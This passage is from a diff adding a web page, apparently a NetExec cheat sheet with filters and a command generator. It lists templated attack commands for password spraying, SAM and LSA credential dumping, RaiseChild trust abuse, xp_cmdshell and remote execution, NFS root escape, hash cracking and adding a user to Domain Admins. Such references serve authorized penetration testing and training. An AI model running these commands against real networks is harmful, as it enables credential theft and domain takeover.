+{id:194,n:"DACL Backup",cat:"LDAP Protocol",sub:"DACL",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Ticket",purp:"Backup DACLs",cmd:"nxc ldap <TARGET> -k --kdcHost <KDC> -M daclread -o TARGET=<TARGETS_FILE> ACTION=backup"},
+{id:195,n:"BloodHound All",cat:"LDAP Protocol",sub:"BloodHound",proto:"LDAP",ph:"enum",noise:"high",acc:"Domain",cred:"Password",purp:"Collect all BH data",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --bloodhound --collection All"},
+{id:196,n:"BloodHound Select",cat:"LDAP Protocol",sub:"BloodHound",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"BH specific collection",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --bloodhound --collection <METHOD1>,<METHOD2>"},
+{id:197,n:"List DCs",cat:"LDAP Protocol",sub:"DC List",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"List Domain Controllers",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --dc-list"},
+{id:198,n:"RaiseChild",cat:"LDAP Protocol",sub:"Trust Abuse",proto:"LDAP",ph:"exploit",noise:"high",acc:"Domain",cred:"Password",purp:"RaiseChild attack",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M raisechild"},
+{id:199,n:"RaiseChild User",cat:"LDAP Protocol",sub:"Trust Abuse",proto:"LDAP",ph:"exploit",noise:"high",acc:"Domain",cred:"Password",purp:"RaiseChild with user",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M raisechild -o USER=<TARGET_USER> USER_ID=<USER_ID>"},
+{id:200,n:"RaiseChild AES",cat:"LDAP Protocol",sub:"Trust Abuse",proto:"LDAP",ph:"exploit",noise:"high",acc:"Domain",cred:"Password",purp:"RaiseChild with AES",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M raisechild -o ETYPE=aes256"},
+{id:201,n:"SCCM Enum LDAP",cat:"LDAP Protocol",sub:"SCCM",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Enumerate SCCM",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M sccm -o REC_RESOLVE=TRUE"},
+{id:202,n:"Entra ID Sync",cat:"LDAP Protocol",sub:"Entra ID",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Find Entra ID sync",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M entra-id"},
+{id:203,n:"Dump PSO",cat:"LDAP Protocol",sub:"PSO",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Fine-Grained Password Policies",cmd:"netexec ldap <TARGET> -u <USER> -p <PASS> --pso"},
+{id:204,n:"WinRM Spray",cat:"WinRM Protocol",sub:"Password Spray",proto:"WinRM",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"WinRM password spray",cmd:"nxc winrm <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:205,n:"WinRM Basic Auth",cat:"WinRM Protocol",sub:"Authentication",proto:"WinRM",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Basic WinRM auth",cmd:"nxc winrm <TARGET>/24 -u <USER> -p <PASS>"},
+{id:206,n:"WinRM Domain",cat:"WinRM Protocol",sub:"Authentication",proto:"WinRM",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"WinRM with domain",cmd:"nxc winrm <TARGET>/24 -u <USER> -p <PASS> -d <DOMAIN>"},
+{id:207,n:"WinRM Execute",cat:"WinRM Protocol",sub:"Command Exec",proto:"WinRM",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute via WinRM",cmd:"nxc winrm <TARGET> -u <USER> -p <PASS> -X whoami"},
+{id:208,n:"WinRM LAPS",cat:"WinRM Protocol",sub:"LAPS",proto:"WinRM",ph:"enum",noise:"medium",acc:"Network",cred:"LAPS",purp:"WinRM with LAPS",cmd:"nxc winrm <TARGET> -u <LAPS_USER> -p <PASS> --laps"},
+{id:209,n:"WinRM SAM Dump",cat:"WinRM Protocol",sub:"Cred Dump",proto:"WinRM",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump SAM via WinRM",cmd:"nxc winrm <TARGET>/24 -u <USER> -p <PASS> --sam"},
+{id:210,n:"WinRM LSA Dump",cat:"WinRM Protocol",sub:"Cred Dump",proto:"WinRM",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump LSA via WinRM",cmd:"nxc winrm <TARGET>/24 -u <USER> -p <PASS> --lsa"},
+{id:211,n:"MSSQL Spray",cat:"MSSQL Protocol",sub:"Password Spray",proto:"MSSQL",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"MSSQL password spray",cmd:"nxc mssql <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:212,n:"MSSQL Win Auth",cat:"MSSQL Protocol",sub:"Authentication",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Windows auth to MSSQL",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS>"},
+{id:213,n:"MSSQL Domain",cat:"MSSQL Protocol",sub:"Authentication",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"MSSQL with domain",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> -d <DOMAIN>"},
+{id:214,n:"MSSQL Local Auth",cat:"MSSQL Protocol",sub:"Authentication",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Local MSSQL auth",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --local-auth"},
+{id:215,n:"MSSQL Port",cat:"MSSQL Protocol",sub:"Authentication",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Non-default port",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --port <PORT>"},
+{id:216,n:"MSSQL Check Priv",cat:"MSSQL Protocol",sub:"Priv Esc",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Check impersonation",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> -M mssql_priv"},
+{id:217,n:"MSSQL Privesc",cat:"MSSQL Protocol",sub:"Priv Esc",proto:"MSSQL",ph:"exploit",noise:"high",acc:"Network",cred:"Password",purp:"Privilege escalation",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> -M mssql_priv -o ACTION=privesc"},
+{id:218,n:"MSSQL Rollback",cat:"MSSQL Protocol",sub:"Priv Esc",proto:"MSSQL",ph:"post",noise:"medium",acc:"Network",cred:"Password",purp:"Rollback privileges",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> -M mssql_priv -o ACTION=rollback"},
+{id:219,n:"MSSQL Query",cat:"MSSQL Protocol",sub:"Command Exec",proto:"MSSQL",ph:"exploit",noise:"medium",acc:"Network",cred:"Password",purp:"Execute SQL query",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --local-auth -q 'SELECT name FROM master.dbo.sysdatabases;'"},
+{id:220,n:"MSSQL Upload",cat:"MSSQL Protocol",sub:"File Ops",proto:"MSSQL",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Upload file via MSSQL",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --put-file <LOCAL_FILE> <REMOTE_PATH>"},
+{id:221,n:"MSSQL Download",cat:"MSSQL Protocol",sub:"File Ops",proto:"MSSQL",ph:"enum",noise:"medium",acc:"Admin",cred:"Password",purp:"Download file via MSSQL",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --get-file <REMOTE_PATH> <LOCAL_FILE>"},
+{id:222,n:"MSSQL xp_cmdshell",cat:"MSSQL Protocol",sub:"xp_cmdshell",proto:"MSSQL",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute OS command",cmd:"nxc mssql <TARGET> -u <USER> -p <PASS> --local-auth -x whoami"},
+{id:223,n:"MSSQL RID Brute",cat:"MSSQL Protocol",sub:"RID Brute",proto:"MSSQL",ph:"enum",noise:"high",acc:"Network",cred:"Password",purp:"Brute force RIDs",cmd:"nxc mssql <TARGET>/24 -u <USER> -p <PASS> --rid-brute"},
+{id:224,n:"SSH Spray",cat:"SSH Protocol",sub:"Password Spray",proto:"SSH",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"SSH password spray",cmd:"nxc ssh <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:225,n:"SSH Basic Auth",cat:"SSH Protocol",sub:"Authentication",proto:"SSH",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Basic SSH auth",cmd:"nxc ssh <TARGET>/24 -u <USER> -p <PASS>"},
+{id:226,n:"SSH Custom Port",cat:"SSH Protocol",sub:"Authentication",proto:"SSH",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"SSH non-default port",cmd:"nxc ssh <TARGET>/24 --port <PORT>"},
+{id:227,n:"SSH Execute",cat:"SSH Protocol",sub:"Command Exec",proto:"SSH",ph:"exploit",noise:"high",acc:"Network",cred:"Password",purp:"Execute via SSH",cmd:"nxc ssh <TARGET> -u <USER> -p <PASS> -x whoami"},
+{id:228,n:"SSH Upload",cat:"SSH Protocol",sub:"File Ops",proto:"SSH",ph:"exploit",noise:"medium",acc:"Network",cred:"Password",purp:"Upload file via SSH",cmd:"nxc ssh <TARGET> -u <USER> -p <PASS> --put-file <LOCAL_FILE> <REMOTE_PATH>"},
+{id:229,n:"SSH Download",cat:"SSH Protocol",sub:"File Ops",proto:"SSH",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Download file via SSH",cmd:"nxc ssh <TARGET> -u <USER> -p <PASS> --get-file <REMOTE_PATH> <LOCAL_FILE>"},
+{id:230,n:"FTP Spray",cat:"FTP Protocol",sub:"Password Spray",proto:"FTP",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"FTP password spray",cmd:"nxc ftp <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:231,n:"FTP List Dir",cat:"FTP Protocol",sub:"File Listing",proto:"FTP",ph:"enum",noise:"low",acc:"Network",cred:"Password",purp:"List FTP directory",cmd:"nxc ftp <TARGET> -u <USER> -p <PASS> --ls"},
+{id:232,n:"FTP Download",cat:"FTP Protocol",sub:"File Ops",proto:"FTP",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Download via FTP",cmd:"nxc ftp <TARGET> -u <USER> -p <PASS> --get <REMOTE_FILE>"},
+{id:233,n:"FTP Upload",cat:"FTP Protocol",sub:"File Ops",proto:"FTP",ph:"exploit",noise:"medium",acc:"Network",cred:"Password",purp:"Upload via FTP",cmd:"nxc ftp <TARGET> -u <USER> -p <PASS> --put <LOCAL_FILE> <REMOTE_FILE>"},
+{id:234,n:"RDP Basic Spray",cat:"RDP Protocol",sub:"Password Spray",proto:"RDP",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"Basic RDP spray",cmd:"nxc rdp <TARGET>/24 -u <USER> -p <PASS>"},
+{id:235,n:"RDP File Spray",cat:"RDP Protocol",sub:"Password Spray",proto:"RDP",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"RDP spray from files",cmd:"nxc rdp <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:236,n:"RDP Screenshot",cat:"RDP Protocol",sub:"Screenshot",proto:"RDP",ph:"post",noise:"medium",acc:"Network",cred:"Password",purp:"Take RDP screenshot",cmd:"nxc rdp <TARGET> -u <USER> -p <PASS> --screenshot --screentime <SECONDS>"},
+{id:237,n:"RDP NLA Screenshot",cat:"RDP Protocol",sub:"Screenshot",proto:"RDP",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Screenshot without NLA",cmd:"nxc rdp <TARGET> --nla-screenshot"},
+{id:238,n:"RDP Execute",cat:"RDP Protocol",sub:"Command Exec",proto:"RDP",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute via RDP",cmd:"netexec rdp <TARGET> -u <USER> -p <PASS> -x whoami"},
+{id:239,n:"WMI Spray",cat:"WMI Protocol",sub:"Password Spray",proto:"WMI",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"WMI password spray",cmd:"nxc wmi <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE>"},
+{id:240,n:"WMI No Bruteforce",cat:"WMI Protocol",sub:"Password Spray",proto:"WMI",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"WMI spray no bruteforce",cmd:"nxc wmi <TARGET>/24 -u <USERS_FILE> -p <PASSWORDS_FILE> --no-bruteforce"},
+{id:241,n:"WMI Win Auth",cat:"WMI Protocol",sub:"Authentication",proto:"WMI",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Windows auth via WMI",cmd:"nxc wmi <TARGET> -u <USER> -p <PASS>"},
+{id:242,n:"WMI Domain",cat:"WMI Protocol",sub:"Authentication",proto:"WMI",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"WMI with domain",cmd:"nxc wmi <TARGET> -u <USER> -p <PASS> -d <DOMAIN>"},
+{id:243,n:"WMI Local Auth",cat:"WMI Protocol",sub:"Authentication",proto:"WMI",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Local WMI auth",cmd:"nxc wmi <TARGET> -u <USER> -p <PASS> --local-auth"},
+{id:244,n:"WMI Execute",cat:"WMI Protocol",sub:"Command Exec",proto:"WMI",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute via WMI",cmd:"nxc wmi <TARGET> -u <USER> -p <PASS> -x whoami"},
+{id:245,n:"NFS Detect",cat:"NFS Protocol",sub:"Enumeration",proto:"NFS",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Detect NFS server",cmd:"nxc nfs <TARGET>"},
+{id:246,n:"NFS Shares",cat:"NFS Protocol",sub:"Enumeration",proto:"NFS",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Enumerate NFS shares",cmd:"nxc nfs <TARGET> --shares"},
+{id:247,n:"NFS List Files",cat:"NFS Protocol",sub:"Enumeration",proto:"NFS",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"List files on share",cmd:"nxc nfs <TARGET> --share '<SHARE_PATH>' --ls '/'"},
+{id:248,n:"NFS Enum All",cat:"NFS Protocol",sub:"Enumeration",proto:"NFS",ph:"enum",noise:"medium",acc:"Network",cred:"None",purp:"Enumerate all files",cmd:"nxc nfs <TARGET> --enum-shares"},
+{id:249,n:"NFS Enum Depth",cat:"NFS Protocol",sub:"Enumeration",proto:"NFS",ph:"enum",noise:"medium",acc:"Network",cred:"None",purp:"Enum with custom depth",cmd:"nxc nfs <TARGET> --enum-shares <DEPTH>"},
+{id:250,n:"NFS Download",cat:"NFS Protocol",sub:"File Ops",proto:"NFS",ph:"enum",noise:"medium",acc:"Network",cred:"None",purp:"Download file via NFS",cmd:"nxc nfs <TARGET> --share <SHARE_PATH> --get-file <REMOTE_FILE> <LOCAL_FILE>"},
+{id:251,n:"NFS Upload",cat:"NFS Protocol",sub:"File Ops",proto:"NFS",ph:"exploit",noise:"high",acc:"Network",cred:"None",purp:"Upload file via NFS",cmd:"nxc nfs <TARGET> --share <SHARE_PATH> --put-file <LOCAL_FILE> <REMOTE_FILE>"},
+{id:252,n:"NFS Root Escape Get",cat:"NFS Protocol",sub:"Root Escape",proto:"NFS",ph:"exploit",noise:"high",acc:"Network",cred:"None",purp:"Download via root escape",cmd:"nxc nfs <TARGET> --get-file <REMOTE_PATH> <LOCAL_FILE>"},
+{id:253,n:"NFS Root Escape Put",cat:"NFS Protocol",sub:"Root Escape",proto:"NFS",ph:"exploit",noise:"high",acc:"Network",cred:"None",purp:"Upload via root escape",cmd:"nxc nfs <TARGET> --put-file <LOCAL_FILE> <REMOTE_PATH>"},
+{id:254,n:"NFS List Root",cat:"NFS Protocol",sub:"Root Escape",proto:"NFS",ph:"exploit",noise:"high",acc:"Network",cred:"None",purp:"List root filesystem",cmd:"nxc nfs <TARGET> --ls '/'"},
+{id:255,n:"smbclient Anon",cat:"External Tools",sub:"SMB Tools",proto:"External",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Anonymous SMB enum",cmd:'smbclient -N -U "" -L \\\\\\\\<TARGET>'},
+{id:256,n:"rpcclient Anon",cat:"External Tools",sub:"SMB Tools",proto:"External",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Anonymous RPC enum",cmd:'rpcclient -N -U "" -L \\\\\\\\<TARGET>'},
+{id:257,n:"rpcclient enumdomusers",cat:"External Tools",sub:"SMB Tools",proto:"External",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"RPC user enumeration",cmd:"rpcclient \$> enumdomusers"},
+{id:258,n:"Nmap SMB Signing",cat:"External Tools",sub:"Network Scan",proto:"External",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"Check SMB signing",cmd:"nmap --script smb-security-mode.nse,smb2-security-mode.nse -p445 <TARGET>"},
+{id:259,n:"Hashcat ASREPRoast",cat:"External Tools",sub:"Password Crack",proto:"External",ph:"cred",noise:"low",acc:"Local",cred:"None",purp:"Crack ASREPRoast hashes",cmd:"hashcat -m18200 <HASHES_FILE> <WORDLIST>"},
+{id:260,n:"Hashcat Kerberoast",cat:"External Tools",sub:"Password Crack",proto:"External",ph:"cred",noise:"low",acc:"Local",cred:"None",purp:"Crack Kerberoast hashes",cmd:"hashcat -m13100 <HASHES_FILE> <WORDLIST>"},
+{id:261,n:"PowerShell Add DA",cat:"External Tools",sub:"PowerShell",proto:"External",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Add user to Domain Admins",cmd:"powershell.exe \"Invoke-Command -ComputerName <DC> -ScriptBlock {Add-ADGroupMember -Identity 'Domain Admins' -Members <USER>}\""}
+];
+const filters={proto:[],phase:[],acc:[],cred:[],noise:[]};
+const phLabels={setup:'Setup',recon:'Reconnaissance',enum:'Enumeration',cred:'Credential Access',exploit:'Exploitation',post:'Post-Exploitation'};
+let mode='learning',search='';
+
+document.addEventListener('DOMContentLoaded',()=>{
+initFilters();render();
+document.getElementById('search').addEventListener('input',e=>{search=e.target.value.toLowerCase();render()});
+document.getElementById('total').textContent=cmds.length;
+console.log('NetExec Reference: '+cmds.length+' commands loaded');
+});
+
+function initFilters(){
+const protos=['Setup','General','SMB','LDAP','WinRM','MSSQL','SSH','FTP','RDP','WMI','NFS','External'];
+const phases=['setup','recon','enum','cred','exploit','post'];
+const accs=['Local','Network','Domain','Admin','DC Admin'];
+const creds=['None','Password','Hash','Ticket','Certificate','LAPS','Database'];
+const noises=['low','medium','high'];
+
+mkFilters('f-proto','proto',protos,p=>cmds.filter(c=>c.proto===p).length);
+mkFilters('f-phase','phase',phases,p=>cmds.filter(c=>c.ph===p).length,phLabels);
+mkFilters('f-access','acc',accs,a=>cmds.filter(c=>c.acc===a).length);
+mkFilters('f-cred','cred',creds,c=>cmds.filter(x=>x.cred===c).length);
+mkFilters('f-noise','noise',noises,n=>cmds.filter(c=>c.noise===n).length,{low:'Low',medium:'Medium',high:'High'});
+}
+
+function mkFilters(id,type,vals,countFn,labels={}){
+const el=document.getElementById(id);
+el.innerHTML=vals.map(v=>`<label class="filter-opt"><input type="checkbox" data-type="${type}" data-val="${v}"><span class="filter-label">${labels[v]||v}</span><span class="filter-count">${countFn(v)}</span></label>`).join('');
+el.querySelectorAll('input').forEach(cb=>cb.addEventListener('change',e=>{
+const t=e.target.dataset.type,v=e.target.dataset.val;
+if(e.target.checked){if(!filters[t].includes(v))filters[t].push(v)}
+else{filters[t]=filters[t].filter(x=>x!==v)}
+e.target.closest('.filter-opt').classList.toggle('active',e.target.checked);
+render();
+}));
+}
+
+function resetFilters(){
+Object.keys(filters).forEach(k=>filters[k]=[]);
+document.querySelectorAll('.filter-opt input').forEach(cb=>{cb.checked=false;cb.closest('.filter-opt').classList.remove('active')});
+document.getElementById('search').value='';search='';render();
+}
+
+function filterCmds(){
+return cmds.filter(c=>{
+if(search){const s=[c.n,c.cat,c.sub,c.proto,c.purp,c.cmd].join(' ').toLowerCase();if(!s.includes(search))return false}
+if(filters.proto.length&&!filters.proto.includes(c.proto))return false;
+if(filters.phase.length&&!filters.phase.includes(c.ph))return false;
+if(filters.acc.length&&!filters.acc.includes(c.acc))return false;
+if(filters.cred.length&&!filters.cred.includes(c.cred))return false;
+if(filters.noise.length&&!filters.noise.includes(c.noise))return false;
+return true;
+});
+}
+
+function render(){
+const el=document.getElementById('content'),fc=filterCmds();
+document.getElementById('count').textContent=fc.length;
+if(!fc.length){el.innerHTML='<div class="empty"><div class="empty-icon">🔍</div><div class="empty-title">No commands found</div><div class="empty-text">Try adjusting filters</div></div>';return}
+const g={};fc.forEach(c=>{if(!g[c.cat])g[c.cat]=[];g[c.cat].push(c)});
+const cats=['Installation & Setup','General Commands','SMB Protocol','LDAP Protocol','WinRM Protocol','MSSQL Protocol','SSH Protocol','FTP Protocol','RDP Protocol','WMI Protocol','NFS Protocol','External Tools'];
+const icons={['Installation & Setup']:'⚙️',['General Commands']:'📋',['SMB Protocol']:'📁',['LDAP Protocol']:'🔍',['WinRM Protocol']:'🖥️',['MSSQL Protocol']:'🗄️',['SSH Protocol']:'🔐',['FTP Protocol']:'📤',['RDP Protocol']:'🖼️',['WMI Protocol']:'⚡',['NFS Protocol']:'💾',['External Tools']:'🔧'};
+const cls={['Installation & Setup']:'cat-installation',['General Commands']:'cat-general',['SMB Protocol']:'cat-smb',['LDAP Protocol']:'cat-ldap',['WinRM Protocol']:'cat-winrm',['MSSQL Protocol']:'cat-mssql',['SSH Protocol']:'cat-ssh',['FTP Protocol']:'cat-ftp',['RDP Protocol']:'cat-rdp',['WMI Protocol']:'cat-wmi',['NFS Protocol']:'cat-nfs',['External Tools']:'cat-external'};
+let h='';
+cats.forEach(cat=>{if(g[cat]){
+h+=`<section class="category ${cls[cat]}"><div class="cat-header"><div class="cat-icon">${icons[cat]}</div><h2 class="cat-title">${cat}</h2><span class="cat-count">${g[cat].length}</span></div><div class="grid">${g[cat].map(renderCard).join('')}</div></section>`;
+}});
+el.innerHTML=h;
+el.querySelectorAll('.gen-input').forEach(i=>i.addEventListener('input',handleGen));
+el.querySelectorAll('.details-toggle').forEach(b=>b.addEventListener('click',toggleDetails));
+}
+
+function renderCard(c){
+const phs=extractPH(c.cmd),hasPH=phs.length>0;
+return `<div class="card" data-id="${c.id}">
+<div class="card-head"><div class="badges"><span class="badge b-proto">${c.proto}</span><span class="badge b-phase ${c.ph}">${phLabels[c.ph]}</span><span class="badge b-noise ${c.noise}">${c.noise.toUpperCase()}</span></div>
+<h3 class="card-title">${c.n}</h3><p class="card-purpose">${c.purp}</p></div>
+<div class="card-body"><div class="reqs"><div class="req"><span class="req-label">Access:</span> <span class="req-val">${c.acc}</span></div><div class="req"><span class="req-label">Creds:</span> <span class="req-val">${c.cred}</span></div><div class="req"><span class="req-label">Context:</span> <span class="req-val">${c.sub}</span></div></div>
+<div class="cmd-tpl" data-orig="${esc(c.cmd)}">${hlPH(c.cmd)}</div></div>
+${hasPH?renderGen(c.id,c.cmd,phs):renderSimple(c.id,c.cmd)}
+<div class="details"><button class="details-toggle" data-id="${c.id}"><span class="arrow">▼</span> Details</button><div class="details-content" id="det-${c.id}"><div class="detail-row"><span class="detail-label">Subcategory:</span><span class="detail-val">${c.sub}</span></div><div class="detail-row"><span class="detail-label">Command ID:</span><span class="detail-val">#${c.id}</span></div></div></div>
+</div>`;
+}
+
+function extractPH(cmd){const r=/<([A-Z0-9_]+)>/g,m=[];let x;const s=new Set();while((x=r.exec(cmd))!==null){if(!s.has(x[1])){s.add(x[1]);m.push(x[1])}}return m}
+function hlPH(cmd){return esc(cmd).replace(/&lt;([A-Z0-9_]+)&gt;/g,'<span class="ph">&lt;$1&gt;</span>')}
+function esc(t){const d=document.createElement('div');d.textContent=t;return d.innerHTML}
+
+function renderGen(id,cmd,phs){
+const ins=phs.map(p=>`<div class="gen-group"><label class="gen-label">${p}</label><input type="text" class="gen-input" data-id="${id}" data-ph="${p}" placeholder="<${p}>"></div>`).join('');
+return `<div class="gen-section"><div class="gen-title">⚡ Generator</div><div class="gen-inputs">${ins}</div><div class="gen-output" id="out-${id}" data-orig="${esc(cmd)}">${hlPH(cmd)}</div><button class="copy-btn" onclick="copyCmd(${id})">📋 Copy</button></div>`;
+}
+
+function renderSimple(id,cmd){
+return `<div class="gen-section"><div class="gen-title">⚡ Command</div><div class="gen-output" id="out-${id}" data-orig="${esc(cmd)}">${esc(cmd)}</div><button class="copy-btn" onclick="copyCmd(${id})">📋 Copy</button></div>`;
+}
+
+function handleGen(e){
+const id=e.target.dataset.id,el=document.getElementById('out-'+id),orig=el.dataset.orig;
+const ins=document.querySelectorAll(`.gen-input[data-id="${id}"]`);
+let cmd=orig;
+ins.forEach(i=>{
+const ph=i.dataset.ph,v=i.value||`<${ph}>`;
+const re=new RegExp(`<${ph}>`,'g');
+cmd=i.value?cmd.replace(re,`<span class="filled">${esc(v)}</span>`):cmd.replace(re,`<span class="ph">&lt;${ph}&gt;</span>`);
+});
+el.innerHTML=cmd;
+}
+
+function toggleDetails(e){
+const id=e.currentTarget.dataset.id,det=document.getElementById('det-'+id),show=det.classList.toggle('show');
+e.currentTarget.classList.toggle('expanded',show);
+}
+
+function copyCmd(id){
+const el=document.getElementById('out-'+id),cmd=el.textContent||el.innerText;
+navigator.clipboard.writeText(cmd.trim()).then(()=>{
+showToast('Copied!');
+const btn=el.parentElement.querySelector('.copy-btn');
+btn.classList.add('copied');btn.innerHTML='✓ Copied!';
+setTimeout(()=>{btn.classList.remove('copied');btn.innerHTML='📋 Copy'},2e3);
+});
+}
+
+function showToast(msg){const t=document.getElementById('toast');t.textContent=msg;t.classList.add('show');setTimeout(()=>t.classList.remove('show'),2e3)}
+function setMode(m){mode=m;document.body.className='mode-'+m;document.querySelectorAll('.mode-btn').forEach(b=>b.classList.toggle('active',b.dataset.mode===m))}
+console.log('Rendered: '+cmds.length+'/'+cmds.length+' — COMPLETE');
+</script>
+</body>
+</html>
